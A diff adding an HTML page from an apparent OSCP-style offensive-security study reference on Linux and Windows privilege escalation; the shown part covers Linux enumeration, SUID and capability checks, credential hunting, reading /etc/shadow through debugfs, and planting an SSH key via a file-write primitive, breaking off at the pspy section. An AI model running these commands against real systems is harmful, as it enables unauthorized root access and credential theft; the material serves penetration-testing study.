@@ -1,0 +1,1083 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"><meta content="width=device-width,initial-scale=1" name="viewport">
+<title>Privilege escalation</title>
+<meta content="Linux and Windows privilege-escalation workflows with manual fallbacks, credential discovery, patch triage and state-changing cautions." name="description">
+<link href="style.css" rel="stylesheet"><link href="layout.css" rel="stylesheet">
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon">
+<link rel="stylesheet" href="study.css">
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a aria-current="true" href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html" aria-current="page">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="Exploit pages"><a href="privesc.html" aria-current="page">Privilege escalation</a><a href="lpe-card.html">Privilege escalation</a><a href="credentials.html">Credentials</a><a href="script-workflows.html">Script tasks</a></nav></header><div class="reference-utilities" data-layout-ui=""><details class="oscp-safety-banner" id="oscp-tool-policy-warning"><summary>OSCP tool rules</summary><div class="utility-body"><strong>Check the function and prerequisites.</strong> Tool names do not grant permission. Verify exact flags, modules, spoofing/automation restrictions, and Metasploit one-target limits. <a href="oscp-tool-safety.html?study=pen200">Review tool eligibility and command prerequisites</a>.</div></details><details class="study-settings"><summary>Study settings</summary><div class="study-bar" data-layout-ui=""><label for="study-mode-select">Study mode</label><select id="study-mode-select" disabled><option value="all">All content</option><option value="pen200">OSCP / PEN-200</option><option value="gxpn">GXPN</option><option value="gxcs">GXCS</option><option value="gxpt">GXPT</option><option value="osep">OSEP</option><option value="cissp">CISSP</option><option value="cpts">CPTS</option></select><button type="button" class="btn" id="study-mode-apply" disabled>Apply</button><a href="study-hub.html">Study routes</a><a href="index.html?study=all#encyclopedia-map">All content</a><p class="study-mode-status" id="study-mode-status" role="status" aria-live="polite">Study controls need JavaScript. The static Study routes and All content links work without it.</p><div class="study-save-actions" id="study-save-actions" hidden><button class="btn" type="button" id="study-switch-export">Export study recovery</button><button class="btn" type="button" id="study-switch-continue">Continue after export</button><button class="btn" type="button" id="study-switch-cancel">Stay on this page</button></div></div>
+</details></div><noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+<main class="wrap" data-card-density="disclosure" data-collapse="h2" id="main-content" tabindex="-1"><h1>Privilege escalation</h1>
+<aside class="callout good novice-primer">New to this? <strong>Privilege escalation = turn your limited shell into root (Linux) or SYSTEM (Windows).</strong> Fastest start: run the enumerators — <code>linpeas.sh</code> on Linux, <code>winPEASx64.exe</code> on Windows — and read their highlighted findings. This page is the manual fallback and the deeper explanation of each finding. Quick version: <a href="lpe-card.html">LPE quick card</a>.</aside>
+<h2>Tool capability and native fallback references</h2><p class="note"><a href="windows-privilege-baselines.html">Full whoami /priv matrix (36): baseline, path, Windows fallbacks and OSCP labels</a> · <a href="whoami-priv-card.html">Rapid privilege triage</a></p><nav class="task-route-grid" aria-label="Related tool references"><a href="windows-native-fallbacks.html"><strong>Native Windows fallbacks</strong><span>Kerberos, services, DLLs and permissions</span></a><a href="powerup-reference.html"><strong>PowerUp / PowerSploit</strong><span>Escalation enumeration and native verification</span></a><a href="empire-reference.html"><strong>Empire</strong><span>Agents, modules, scripts, server, Starkiller</span></a></nav>
+<p class="note"><a href="script-workflows.html#prepare-script">Choose and run one enumerator</a> · <a href="scripts-card.html">Script card</a> · <a href="host-creds-card.html">Standalone credential card</a> · <a href="stuck-notes.html#privilege-escalation">Stuck? Privesc checklist</a> · <a href="references.html#nav-lolbas">LOLBAS</a>.</p>
+<p class="lede">Move from local context to the smallest verified privilege boundary. Start with identity and delegated rights, then services/tasks, writable trust boundaries, stored secrets, and only then version-dependent local exploits.</p>
+<p class="note"><strong>Need the short form?</strong> The <a href="lpe-card.html">LPE quick card</a> lists the common Linux and Windows escalations as signal → check → exploit, each linking back here for the full method.</p>
+<div class="core-path"><a href="#linux-privilege-escalation"><b>Linux</b><span>Identity → sudo/SUID/capabilities → jobs/services → secrets → kernel triage.</span></a><a href="#windows-privilege-escalation"><b>Windows</b><span>Token → services/tasks → installers/DLLs → secrets → patch triage.</span></a><a href="chains.html"><b>Chain</b><span>Translate each privilege signal into the next capability.</span></a></div>
+
+
+<div class="bar"><div class="bar-in"><input aria-label="Search this page" id="q" placeholder="filter this page…  /" type="search"><span class="tally" id="tal"></span></div></div>
+<div id="doc">
+<section class="block operational-card-section" data-sec="linux privilege escalation">
+<div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="linux-privilege-escalation">Linux privilege escalation</option><option value="windows-privilege-escalation">Windows privilege escalation</option><option value="permission-cases">Permission cases: confirm the process that uses your change</option><option value="gcore-credential-workflow">Process memory: gcore → minimal credential validation</option><option value="unknown-suid-workflow">Unknown or renamed SUID binary → measured effective UID</option><option value="runtime-library-workflow">Runtime shared-object lookup → privileged consumer</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>53</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-major"><a href="#linux-privilege-escalation">Linux privilege escalation</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-first-pass">First pass</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-manual-fallback">Manual fallback when LinPEAS fails</a></li><li class="topic-minor"><a href="#nav-1-identity-environment-and-delegated-privilege">1 · Identity, environment, and delegated privilege</a></li><li class="topic-minor"><a href="#nav-2-privileged-consumers-and-recurring-execution">2 · Privileged consumers and recurring execution</a></li><li class="topic-minor"><a href="#nav-3-effective-permissions-special-bits-mounts-and-groups">3 · Effective permissions, special bits, mounts, and groups</a></li><li class="topic-minor"><a href="#nav-4-credentials-application-context-and-kernel-last">4 · Credentials, application context, and kernel last</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-progressive-enumeration">Progressive enumeration</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-process-monitoring">Process monitoring with pspy</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-kernel-triage">Linux Exploit Suggester — offline triage</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-recent-cves">Recent sudo · glibc · OverlayFS · polkit CVEs</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-exploit-sources">Where to get each Linux PoC and how to build it</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-sudo-abuse-beyond-gtfobins">Sudo abuse beyond GTFOBins</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-sudo-command-hooks">Sudo-allowed programs with command hooks</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-tar-wildcard-options">Privileged archive wildcard option injection ⚠ DESTRUCTIVE</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-sudo-environment">Sudo environment injection</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-trust-something-you-control-patterns">Trust-something-you-control patterns</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-credential-hunting">Credential hunting</a></li><li class="topic-minor"><a href="#linux-privilege-escalation-pgp-gpg-decrypt">PGP / GPG decrypt</a></li><li class="topic-major"><a href="#windows-privilege-escalation">Windows privilege escalation</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-first-pass">First pass</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-manual-fallback">Manual fallback when WinPEAS fails</a></li><li class="topic-minor"><a href="#nav-1-identity-token-host-users-and-policy">1 · Identity, token, host, users, and policy</a></li><li class="topic-minor"><a href="#nav-2-services-scheduled-tasks-startup-and-permissions">2 · Services, scheduled tasks, startup, and permissions</a></li><li class="topic-minor"><a href="#nav-3-credentials-deployment-residue-and-application-configuration">3 · Credentials, deployment residue, and application configuration</a></li><li class="topic-minor"><a href="#nav-4-local-only-services-networking-installer-policy-and-patch-facts">4 · Local-only services, networking, installer policy, and patch facts</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-second-pass">Second-pass enumeration</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-seatbelt">Targeted Seatbelt survey</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-token-privileges">Token privileges ⚠ DESTRUCTIVE</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-privileged-groups">Privileged group membership ⚠ DESTRUCTIVE</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-tool-sources">Where to get the Windows privesc tools and how to build them</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-service-and-installer-abuse">Service and installer abuse ⚠ DESTRUCTIVE</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-dll-hijacking">DLL hijacking ⚠ DESTRUCTIVE</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-scheduled-tasks">Scheduled tasks ⚠ DESTRUCTIVE</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-stored-secrets">Stored secrets</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-runas">Run as another user (RunasCs)</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-uac-bypass-fodhelper">UAC bypass (fodhelper) ⚠ DESTRUCTIVE</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-exploit-suggester">WES-NG patch triage</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-mimikatz">Mimikatz</a></li><li class="topic-minor"><a href="#nav-1-establish-context-and-log-locally">1 · Establish context and log locally</a></li><li class="topic-minor"><a href="#nav-2-choose-the-credential-source">2 · Choose the credential source</a></li><li class="topic-minor"><a href="#nav-3-lsass-material">3 · LSASS material</a></li><li class="topic-minor"><a href="#nav-4-local-sam-and-lsa-secrets">4 · Local SAM and LSA secrets</a></li><li class="topic-minor"><a href="#nav-5-pass-the-hash-and-pass-the-ticket">5 · Pass-the-hash and pass-the-ticket</a></li><li class="topic-minor"><a href="#nav-6-dcsync-only-after-proving-replication-rights">6 · DCSync only after proving replication rights</a></li><li class="topic-minor"><a href="#nav-failure-router">Failure router</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-local-checks-powerup">Local checks (PowerUp)</a></li><li class="topic-minor"><a href="#windows-privilege-escalation-sebackup-diskshadow">SeBackup / diskshadow ⚠ DESTRUCTIVE</a></li><li class="topic-major"><a href="#permission-cases">Permission cases: confirm the process that uses your change</a></li><li class="topic-major"><a href="#gcore-credential-workflow">Process memory: gcore → minimal credential validation</a></li><li class="topic-major"><a href="#unknown-suid-workflow">Unknown or renamed SUID binary → measured effective UID</a></li><li class="topic-major"><a href="#runtime-library-workflow">Runtime shared-object lookup → privileged consumer</a></li><li class="topic-major"><a href="#nav-extended-techniques">Extended Windows & Linux technique notes</a></li></ul></nav><p class="topic-empty" hidden>No matching titles. Use Search site to search inside the notes.</p></details><h2 id="linux-privilege-escalation">Linux privilege escalation</h2><details class="study-compatibility" data-layout-ui="" data-study-modes="gxcs osep"><summary>Study relevance: GXCS · OSEP</summary><div><ul><li data-study-tag="gxcs"><strong>GXCS C02 · Supporting</strong><br>Related baseline material for Linux settings, permissions and logs; the remaining required depth is: Administrative evaluation, service/log context, bounded remediation and verification. <a href="study-gxcs.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-cyber-security-gxcs">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="osep"><strong>OSEP O10 · Supporting</strong><br>Related baseline material for Linux post-access; the remaining required depth is: Dedicated loader/library/consumer-context tasks and failure/restore evidence. <a href="study-osep.html#objective-map">Route status</a> · <a href="https://www.offsec.com/documentation/PEN300-Syllabus.pdf">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li></ul></div></details><p class="chain-link"><a href="output.html#linux-permissions">Decode Linux permissions, ACL masks and highlights</a></p><nav aria-label="Linux privilege-escalation paths" class="state-grid sub-route-map"><a class="state-card" href="#linux-privilege-escalation-first-pass"><b>First pass</b><span>Identity, sudo, SUID/caps, services and secrets.</span></a><a class="state-card" href="#linux-privilege-escalation-manual-fallback"><b>Manual fallback</b><span>Built-ins when automation fails or cannot transfer.</span></a><a class="state-card" href="#linux-privilege-escalation-sudo-abuse-beyond-gtfobins"><b>Delegated rights</b><span>Sudo behavior, hooks and environment control.</span></a><a class="state-card" href="#linux-privilege-escalation-process-monitoring"><b>Processes &amp; jobs</b><span>Observe privileged consumers and recurring execution.</span></a><a class="state-card" href="#linux-privilege-escalation-credential-hunting"><b>Secrets</b><span>Configuration, histories, keys and recoverable material.</span></a><a class="state-card" href="#linux-privilege-escalation-kernel-triage"><b>Kernel triage</b><span>Patch/version evidence before exploit adaptation.</span></a></nav>
+<div class="callout good"><strong>LinPEAS failed or cannot be transferred?</strong> Run the <a href="#linux-privilege-escalation-manual-fallback">manual fallback</a> using built-in utilities. Automation is a second opinion; every usable path still reduces to identity, privileged consumer, controllable input, and trigger.</div>
+<div class="callout"><strong>Unknown binary?</strong> The <a href="references.html#native">native-binary references</a> route to GTFOBins, LOLBAS, WADComs, and HijackLibs. Establish the exact execution context here before selecting a recipe.</div>
+<details class="block sub operator-card" open=""><summary id="linux-privilege-escalation-first-pass">First pass</summary><div class="operator-card-body">
+<p class="note"><strong>Script delivery:</strong> <a href="penelope.html#pen-linux">Penelope modules</a> first, because they need no web server and leave no transfer to clean up. Manual transfer from <a href="transfers.html#nav-kali-linux-unix">Kali → Linux</a> is the fallback.</p>
+<pre>
+<button class="copy" type="button">copy</button>
+<code>id; sudo -l; cat /etc/doas.conf 2&gt;/dev/null
+find / -perm -4000 -type f 2&gt;/dev/null
+getcap -r / 2&gt;/dev/null
+cat /etc/crontab; systemctl list-timers --all
+ss -lntp; ps aux --forest
+# Second opinion while you keep checking by hand (Penelope menu, F12):
+#   run lse            run peass_ng          run upload_privesc_scripts pspy
+# No Penelope session: ./linpeas.sh -q &gt; linpeas.out 2&gt;&amp;1
+# Every script hit is a lead to validate, not proof.</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-manual-fallback">Manual fallback when LinPEAS fails</summary><div class="operator-card-body">
+<div class="callout"><strong>Fast order:</strong> identity → delegated privilege → privileged consumers → writable dependencies → credentials → containers/mounts → kernel last. Save output where possible, but read each result before continuing.</div>
+<h3 id="nav-1-identity-environment-and-delegated-privilege">1 · Identity, environment, and delegated privilege</h3>
+<pre><button class="copy" type="button">copy</button><code>id
+groups
+whoami
+hostname -f 2&gt;/dev/null || hostname
+uname -a
+cat /etc/os-release 2&gt;/dev/null
+sudo -l
+cat /etc/sudoers 2&gt;/dev/null
+cat /etc/doas.conf 2&gt;/dev/null
+env | sort
+printf 'PATH=%s\nUMASK=' "$PATH"; umask
+getent passwd
+getent group</code></pre>
+<div class="callout warn"><strong>Decision:</strong> read every allowed command's help/man page and every referenced script or config. Check preserved environment variables, wildcards, relative child commands, pagers, interpreters, writable arguments and whether the command can read or write arbitrary files.</div>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-2-privileged-consumers-and-recurring-execution">2 · Privileged consumers and recurring execution</summary>
+<details class="recipe-variants" id="event-consumer-context" data-topic-aliases="filesystem watcher FileSystemWatcher event filter callback trigger timer consumer"><summary>Event-driven input → callback actor → observed effect</summary><div class="variant-body"><ol class="task-steps"><li>Identify the watched path/filter, object or message, exact callback and consumer actor. Distinguish scheduled, event-driven and human consumption.</li><li>Establish the event/trigger and launch context. Preserve configuration/baseline and use one controlled marker when verifying consumption.</li><li>Record expected output and timing. Duplicate events, dropped/overflowed notifications and cleanup races can change the observation; do not assume exactly one callback.</li><li>Verify actor/effect separately from status, then restore only created files/configuration and retain the causal evidence.</li></ol></div></details>
+
+<div class="details-body"><pre><button class="copy" type="button">copy</button><code>ps auxwwf
+ps -eo user,pid,ppid,lstart,cmd --forest
+cat /etc/crontab 2&gt;/dev/null
+ls -la /etc/cron.* /var/spool/cron 2&gt;/dev/null
+systemctl list-timers --all 2&gt;/dev/null
+systemctl list-unit-files --state=enabled 2&gt;/dev/null
+systemctl --type=service --state=running 2&gt;/dev/null
+ss -lntup
+ss -lxnp
+
+# For a candidate service/timer, follow the dependency chain
+systemctl cat $UNIT
+systemctl show $UNIT -p User -p Group -p ExecStart -p EnvironmentFiles -p WorkingDirectory
+tr '\0' ' ' &lt;/proc/$PID/cmdline; printf '\n'
+tr '\0' '\n' &lt;/proc/$PID/environ
+readlink -f /proc/$PID/cwd</code></pre>
+<p class="note">If a short-lived job is not visible in <code>ps</code>, watch <code>/proc</code> manually or use the separate pspy section. The important observation is the full command, execution identity, dependencies, working directory, and recurrence or restart trigger.</p></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-3-effective-permissions-special-bits-mounts-and-groups">3 · Effective permissions, special bits, mounts, and groups</summary>
+<div class="details-body"><pre><button class="copy" type="button">copy</button><code># Special execution properties
+find / -xdev -type f -perm -4000 -ls 2&gt;/dev/null
+find / -xdev -type f -perm -2000 -ls 2&gt;/dev/null
+getcap -r / 2&gt;/dev/null
+
+# High-value writable locations; avoid dumping every writable file on the host
+find /etc /opt /usr/local /var/www /var/backups -xdev -writable -ls 2&gt;/dev/null
+find / -xdev -type d -writable \( -user root -o -group root \) -ls 2&gt;/dev/null
+getfacl -p "$CHECK_PATH" 2&gt;/dev/null
+namei -l "$CHECK_PATH"
+
+# Filesystems and trust boundaries
+findmnt
+cat /etc/fstab 2&gt;/dev/null
+cat /etc/exports 2&gt;/dev/null
+mount
+ls -l /var/run/docker.sock /run/containerd/containerd.sock 2&gt;/dev/null
+docker info 2&gt;/dev/null
+lxc list 2&gt;/dev/null</code></pre>
+<div class="callout warn"><strong>Decision:</strong> membership in <code>docker</code>, <code>lxd</code>, <code>disk</code>, or similar groups can be equivalent to elevated host access, but prove what the current socket/device/mount permits. For SUID, capabilities, ACLs, and writable paths, identify the privileged consumer and trigger before modifying anything.</div>
+<p class="note">A capability is file-scoped root power without SUID. Beyond <code>cap_setuid</code>/<code>cap_dac_read_search</code>, watch for <code>cap_net_raw</code> on a binary you can run (often <code>tcpdump</code> or a <code>python3</code>): it lets an unprivileged user capture traffic. Sniff the relevant interface/port while a service or scheduled job authenticates and read a plaintext credential off loopback. Check GTFOBins “Capabilities” for the exact binary.</p>
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled" data-copy-shell="bash"><code># Member of the "disk" group -&gt; raw read of the filesystem device = read any file as root
+# Find the root device, then read a target file with debugfs (read-only, no mount needed):
+df -h /                                   # identify the backing device, e.g. /dev/sda1
+debugfs /dev/sda1 -R "cat /etc/shadow"    # or: cat /root/.ssh/id_rsa  /root/root.txt
+# debugfs is interactive too: debugfs /dev/sda1  then  cat &lt;path&gt;  /  dump &lt;path&gt; /tmp/out</code></pre></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-4-credentials-application-context-and-kernel-last">4 · Credentials, application context, and kernel last</summary>
+<div class="details-body"><pre><button class="copy" type="button">copy</button><code># Current-user residue
+ls -la ~ ~/.ssh 2&gt;/dev/null
+cat ~/.bash_history ~/.zsh_history ~/.python_history 2&gt;/dev/null
+find /home /root -maxdepth 3 -type f \( -name 'id_*' -o -name '*.kdbx' -o -name '*.ppk' -o -name '*.pgp' \) -ls 2&gt;/dev/null
+
+# Focused application/configuration search
+find /var/www /opt /srv /var/backups -type f -readable \( -name '*.conf' -o -name '*.ini' -o -name '*.env' -o -name '*.yml' -o -name '*.yaml' -o -name '*.bak' \) -ls 2&gt;/dev/null
+grep -RniE 'pass(word|wd)?|secret|token|api.?key|connection.?string' /var/www /opt /srv 2&gt;/dev/null
+
+# Patch/kernel facts are a final candidate source, not the first move
+uname -a
+cat /proc/version
+cat /etc/os-release 2&gt;/dev/null
+sysctl kernel.unprivileged_userns_clone 2&gt;/dev/null</code></pre>
+<div class="recheck-strip"><strong>Manual-pass reset:</strong> any recovered password, key, group capability, socket, mount, service account, writable dependency, or internal listener changes the context. Test the smallest capability, then restart the pass from the new identity.</div></div>
+</details>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-progressive-enumeration">Progressive enumeration</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Penelope session (F12): quick level-0 pass in memory, or upload for flags
+run lse
+run upload_privesc_scripts lse
+
+# Fallback: pre-stage the current upstream release and transfer by hand
+mkdir -p $TOOLS
+curl -fL https://github.com/diego-treitos/linux-smart-enumeration/releases/latest/download/lse.sh -o $TOOLS/lse.sh
+
+# Target: LSE exposes the highest-value findings first
+chmod 700 lse.sh
+./lse.sh -i
+./lse.sh -l1 -i
+./lse.sh -l2 -i | less -r
+
+# Focus a repeat pass on likely privilege paths
+./lse.sh -l1 -i -s usr,sud,fst,ret,srv,ctn
+
+# Disable LSE's 60-second watcher when pspy will monitor processes separately
+./lse.sh -l1 -i -p 0
+
+# Escalation order: manual checks -&gt; LSE -&gt; LinPEAS/pspy as needed.
+# Automated enumeration produces candidates, not proof of exploitability.</code></pre>
+<p class="note">Already staged on this Kali: <code>$TOOLS/lse.sh</code> (also <code>linpeas.sh</code>, <code>pspy32</code>/<code>pspy64</code>, <code>linux-exploit-suggester.sh</code> in <code>$TOOLS/</code>).</p>
+</div></details>
+<details class="block sub operator-card"><summary id="lin-authorized-keys-overwrite">Write primitive &rarr; authorized_keys</summary><div class="operator-card-body">
+<p class="note">When you hold an arbitrary file-write as a user (traversal, upload-to-path, a writable backup/script run by that user), the highest-leverage target is often that user&rsquo;s <code>~/.ssh/authorized_keys</code>: it converts a single write into an interactive key-based login as them.</p><p class="command-context">Kali · Bash · generate a key, then use the write primitive to place the public half</p><pre><button class="copy" type="button">copy</button><code>ssh-keygen -t ed25519 -f ./id_oscp -N ''        # your throwaway key pair
+cat id_oscp.pub                                 # this single line is the payload
+
+# Preconditions to confirm first:
+#  - the target user's home path and that SSH accepts key auth (PubkeyAuthentication yes)
+#  - the write lands at &lt;home&gt;/.ssh/authorized_keys (create .ssh, mode 700; file mode 600)
+#  - a full overwrite removes existing keys; append if the primitive allows it
+
+ssh -i ./id_oscp user@$IP</code></pre><p class="note">If the write is as root (e.g. a root-run cron over a path you control), target <code>/root/.ssh/authorized_keys</code> for a direct root shell. Record that you overwrote the file so it can be restored. See <a href="privesc.html">Linux privilege escalation</a> and <a href="lpe-card.html">the LPE card</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="linux-privilege-escalation-process-monitoring">Process monitoring with pspy</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Penelope session (F12): architecture-matched pspy64/pspy32 into the shell's cwd
